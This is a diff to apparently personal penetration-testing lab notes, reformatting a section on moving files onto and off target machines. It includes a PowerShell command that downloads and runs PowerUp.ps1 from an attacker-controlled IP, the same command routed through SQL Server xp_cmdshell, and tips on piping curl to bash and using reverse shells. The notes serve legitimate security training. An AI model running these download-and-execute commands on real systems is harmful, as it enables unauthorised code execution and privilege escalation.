@@ -224,16 +224,15 @@ to verify it is behaving like an smtp server
 *nishang* - folder for powershell reverse shell scripts. (HTP tally and other videos
 
 ## Infiltration/Exfiltration
-```
-wget
-Windows powershell version of wget ex:
+* wget
+* Windows powershell version of wget ex:
 IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-  -- If you are in cmd.exe, or using xp_cmdshell, you need to type "powershell" first and put the whole command in quotes
-curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
-base64 encode file, copy contents, then paste where needed
-See if tftp or ftp are running and connect with them
-Write your own files (bind shells or reverse shells)
-```
+   * If you are in cmd.exe, or using xp_cmdshell, you need to type "powershell" first and put the whole command in quotes( SQL> xp_cmdshell "powershell IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')"
+* curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
+* base64 encode file, copy contents, then paste where needed
+* See if tftp or ftp are running and connect with them
+* Write your own files (bind shells or reverse shells)
+
 
 ## CMS Exploitation/Info 
 ```sh
